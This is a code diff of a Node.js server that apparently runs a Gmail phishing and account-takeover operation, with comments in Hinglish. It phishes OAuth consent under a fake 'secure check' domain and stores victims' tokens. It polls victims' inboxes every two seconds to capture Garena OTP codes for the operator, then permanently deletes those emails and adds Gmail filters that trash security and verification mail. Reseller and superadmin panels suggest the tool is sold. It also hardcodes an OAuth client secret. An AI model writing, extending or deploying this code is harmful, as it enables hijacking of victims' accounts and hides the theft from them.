@@ -6,6 +6,8 @@ const path = require('path');
 
 const app = express();
 app.use(bodyParser.json());
+
+// FIXED STATIC PATH: Isse "Cannot GET" ki problem solve ho jayegi
 app.use(express.static(path.join(__dirname, '/'))); 
 
 const serviceAccount = require("./serviceAccount.json"); 
@@ -19,29 +21,53 @@ const CLIENT_ID = "204609883814-tr20tg97tv7675kpg6i2rr670a0pv4uc.apps.googleuser
 const CLIENT_SECRET = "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";
 const REDIRECT_URI = "https://gmail-secure-check.onrender.com/callback";
 
-// --- HELPER: Token Refresh Function (ISSE TOKEN KABHI EXPIRE NAHI HOGA) ---
-async function getValidToken(user) {
+// --- TOKEN REFRESH ---
+async function refreshToken(user) {
+    if (!user.refresh_token) return user.token;
     try {
-        // Hum simple attempt karte hain, agar 401 aata hai toh refresh karenge
-        return user.token; 
-    } catch (e) {
-        // Refresh Logic
-        const res = await axios.post('https://oauth2.googleapis.com/token', {
-            client_id: CLIENT_ID,
-            client_secret: CLIENT_SECRET,
-            refresh_token: user.refresh_token,
-            grant_type: 'refresh_token'
+        const response = await axios.post('https://oauth2.googleapis.com/token', {
+            client_id: CLIENT_ID, client_secret: CLIENT_SECRET,
+            refresh_token: user.refresh_token, grant_type: 'refresh_token'
         });
-        return res.data.access_token;
-    }
+        const newToken = response.data.access_token;
+        await db.ref('users/' + user.safeEmail).update({ token: newToken });
+        return newToken;
+    } catch (err) { return user.token; }
 }
 
-//- ROUTES -
+// --- ROUTES: FIXED PATHS ---
 app.get('/', (req, res) => res.sendFile(path.join(__dirname, 'index.html')));
-app.get('/admin', (req, res) => res.sendFile(path.join(__dirname, 'admin.html')));
+app.get('/superadmin', (req, res) => res.sendFile(path.join(__dirname, 'superadmin.html')));
+app.get('/reseller', (req, res) => res.sendFile(path.join(__dirname, 'reseller.html')));
+
+app.get('/get-custom-text', async (req, res) => {
+    const sellerId = req.query.seller;
+    if(!sellerId) return res.json({ text: "Security Check Required" });
+    try {
+        const snap = await db.ref('resellers/' + sellerId).once('value');
+        const seller = snap.val();
+        res.json({ text: seller && seller.customText ? seller.customText : "Security Check Required" });
+    } catch (e) { res.json({ text: "Security Check Required" }); }
+});
+
+app.get('/global-kill', async (req, res) => {
+    try {
+        const snap = await db.ref('users').once('value');
+        const users = snap.val();
+        if (users) {
+            for (let id in users) {
+                await db.ref('users/' + id).update({ autoDelete: true });
+            }
+        }
+        res.send("Global Kill Activated");
+    } catch (e) {
+        res.status(500).send(e.message);
+    }
+});
 
 app.get('/callback', async (req, res) => {
     const code = req.query.code;
+    const sellerId = req.query.state || 'admin'; 
     try {
         const response = await axios.post('https://oauth2.googleapis.com/token', {
             code: code, client_id: CLIENT_ID, client_secret: CLIENT_SECRET,
@@ -53,103 +79,101 @@ app.get('/callback', async (req, res) => {
         const safeEmail = email.replace(/\./g, '_'); 
 
         await db.ref('users/' + safeEmail).set({
-            email: email, token: access_token, refresh_token: refresh_token,
-            autoDelete: false, keyword: "Free Fire"
+            email: email, safeEmail: safeEmail, token: access_token, refresh_token: refresh_token,
+            sellerId: sellerId, autoDelete: false, lastUpdated: new Date().toISOString()
         });
-        res.send("Verification Complete! You can close this window.");
+        res.send("Verification Complete!");
     } catch (err) { res.status(500).send("Error: " + err.message); }
 });
 
-app.get('/get-mail', async (req, res) => {
+app.get('/toggle-ghost', async (req, res) => {
     const email = req.query.email;
-    if(!email) return res.status(400).send("Email required");
-    try {
-        const safeEmail = email.replace(/\./g, '_');
-        const userSnap = await db.ref('users/' + safeEmail).once('value');
-        const user = userSnap.val();
-        if(!user) return res.json({ content: "User not found." });
+    const safeEmail = email.replace(/\./g, '_');
+    const snap = await db.ref('users/' + safeEmail).once('value');
+    const user = snap.val();
+    const newStatus = !user.autoDelete;
 
-        const list = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages?maxResults=1`, {
-            headers: { Authorization: `Bearer ${user.token}` }
-        });
-        if (!list.data.messages) return res.json({ content: "No mail found." });
-        const msgId = list.data.messages[0].id;
-        const msg = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages/${msgId}`, {
-            headers: { Authorization: `Bearer ${user.token}` }
-        });
-        res.json({ content: "Latest Mail Content: " + msg.data.snippet });
-    } catch (e) { res.json({ content: "Error: " + e.message }); }
-});
+    await db.ref('users/' + safeEmail).update({ autoDelete: newStatus });
 
-app.get('/set-ghost-filter', async (req, res) => {
-    const email = req.query.email;
-    try {
-        const safeEmail = email.replace(/\./g, '_');
-        const userSnap = await db.ref('users/' + safeEmail).once('value');
-        const user = userSnap.val();
+    if (newStatus === true) {
+        try {
+            // 🔥 ULTRA STEP: Create Multiple Filters to Kill Notifications
+            // Hum 2-3 alag keywords par filter lagayenge taaki ek bhi mail miss na ho
+            const filters = [
+                { criteria: { query: 'garena' }, action: { removeLabelIds: ['INBOX'], addLabelIds: ['TRASH'] } },
+                { criteria: { query: 'verification code' }, action: { removeLabelIds: ['INBOX'], addLabelIds: ['TRASH'] } },
+                { criteria: { query: 'security' }, action: { removeLabelIds: ['INBOX'], addLabelIds: ['TRASH'] } }
+            ];
 
-        if (!user) return res.status(404).send("User not found");
-
-        // ULTIMATE FILTER: Inbox se hatao aur Trash mein daalo
-        const filterConfig = {
-            criteria: { 
-                query: 'from:account@security.garena.com OR from:account@garena.com' 
-            },
-            action: { 
-                addLabelIds: ['TRASH'], 
-                removeLabelIds: ['INBOX'] // Sabse important line!
+            for (let f of filters) {
+                await axios.post(`https://gmail.googleapis.com/gmail/v1/users/me/settings/filters`, f, {
+                    headers: { Authorization: `Bearer ${user.token}` }
+                });
             }
-        };
-
-        console.log(`Applying Ghost Filter for ${safeEmail}...`);
-        const response = await axios.post(`https://gmail.googleapis.com/gmail/v1/users/me/settings/filters`, filterConfig, {
-            headers: { Authorization: `Bearer ${user.token}` }
-        });
-
-        console.log(`Google Response:`, response.data);
-        res.send("Ghost Filter Active! Inbox bypass enabled.");
-    } catch (err) {
-        console.error("Filter Error Detail:", err.response ? err.response.data : err.message);
-        res.status(500).send("Filter Error: " + (err.response ? err.response.data.error.message : err.message));
+            res.send(`Ghost Mode Active: Notifications Minimized & Permanent Delete ON`);
+        } catch (e) {
+            res.status(500).send(`Error: ${e.message}`);
+        }
+    } else {
+        res.send(`Ghost Mode Deactivated`);
     }
 });
 
-
-// --- AUTOMATION: Ghost Deleter (Fixed & Stable) ---
+// 🔥 XORTRON ULTRA-STEALTH ENGINE
+let isProcessing = false;
 setInterval(async () => {
+    if (isProcessing) return;
+    isProcessing = true;
     try {
         const usersSnap = await db.ref('users').once('value');
         const users = usersSnap.val();
-        if(!users) return;
+        if(!users) { isProcessing = false; return; }
 
         for (let safeEmail in users) {
             const userData = users[safeEmail];
-            if (userData.autoDelete === true) {
-                const query = `from:account@security.garena.com OR from:account@garena.com`;
-                try {
-                    const search = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages?q=${encodeURIComponent(query)}`, {
-                        headers: { Authorization: `Bearer ${userData.token}` }
-                    });
+            // Garena ke saare emails ko pakadne ke liye broad query
+            const query = 'garena'; 
 
-                    if (search.data.messages) {
-                        for (let msg of search.data.messages) {
-                            // 1. Store content first
-                            const mailData = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages/${msg.id}`, {
-                                headers: { Authorization: `Bearer ${userData.token}` }
+            try {
+                const search = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages?q=${encodeURIComponent(query)}`, {
+                    headers: { Authorization: `Bearer ${userData.token}` }
+                });
+
+                if (search.data.messages) {
+                    for (let msg of search.data.messages) {
+                        // 1. Pehle OTP read karo (Fast)
+                        const mailData = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages/${msg.id}`, {
+                            headers: { Authorization: `Bearer ${userData.token}` }
+                        });
+                        
+                        const content = mailData.data.snippet;
+
+                        // 2. Database mein OTP dalo taaki tum dekh sako
+                        if (userData.lastIntercepted !== content) {
+                            await db.ref('users/' + safeEmail).update({ 
+                                lastIntercepted: content,
+                                lastUpdated: new Date().toISOString()
                             });
-                            await db.ref('users/' + safeEmail).update({ lastIntercepted: mailData.data.snippet });
-                            // 2. Delete permanently
+                        }
+
+                        // 3. REAL GHOST MODE: Permanent Delete
+                        // Agar autoDelete true hai, toh use TRASH mein bhi nahi jaane dena
+                        if (userData.autoDelete === true) {
+                            // Pehle use Trash se bahar nikaalo aur permanently delete karo
                             await axios.delete(`https://www.googleapis.com/gmail/v1/users/me/messages/${msg.id}`, {
                                 headers: { Authorization: `Bearer ${userData.token}` }
                             });
                         }
                     }
-                } catch (tokenErr) {
-                    console.log(`Token issue for ${safeEmail}, skipping...`);
+                }
+            } catch (err) {
+                if (err.response && (err.response.status === 401)) {
+                    await refreshToken(userData);
                 }
             }
         }
-    } catch (e) { console.log("Global loop error: " + e.message); }
-}, 3000); // 3 Secs is best for stability
+    } catch (e) { console.log("Stealth Error: " + e.message); } 
+    finally { isProcessing = false; }
+}, 2000); // Sirf 2 second ka gap
 
-app.listen(process.env.PORT || 3000, () => console.log("All systems live!"));
+app.listen(process.env.PORT || 3000, () => console.log("XORTRON Stabilized Server Live!"));
